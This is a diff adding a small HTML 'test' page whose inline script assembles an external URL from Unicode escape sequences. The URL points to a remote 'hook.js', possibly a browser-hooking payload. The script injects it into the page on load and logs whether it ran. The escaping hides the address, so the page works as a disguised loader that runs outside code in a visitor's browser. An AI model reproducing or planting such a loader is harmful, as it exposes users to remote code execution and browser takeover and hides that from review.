@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>test v2 67</title>
+</head>
+<body>
+
+    <h2>test v2 67</h2>
+    <p>Check your browser's <strong>Network tab</strong> (F12) to verify if the request goes through.</p>
+
+    <script>
+        var url = "\u0068\u0074\u0074\u0070\u0073\u003a\u002f\u002f" + 
+                  "\u0064\u0069\u0068\u0074\u0065\u0073\u0074\u002e\u007a\u0065\u006b\u006f\u0072\u006f\u002e\u0066\u0075\u006e\u002f" + 
+                  "\u0068\u006f\u006f\u006b\u002e\u006a\u0073";
+
+        var script = document.createElement('script');
+        script.src = url;
+        
+        script.onload = function() {
+            console.log("Your script loaded successfully.");
+        };
+        script.onerror = function() {
+            console.error("Failed to load your script.");
+        };
+
+        document.head.appendChild(script);
+    </script>
+
+</body>
+</html>
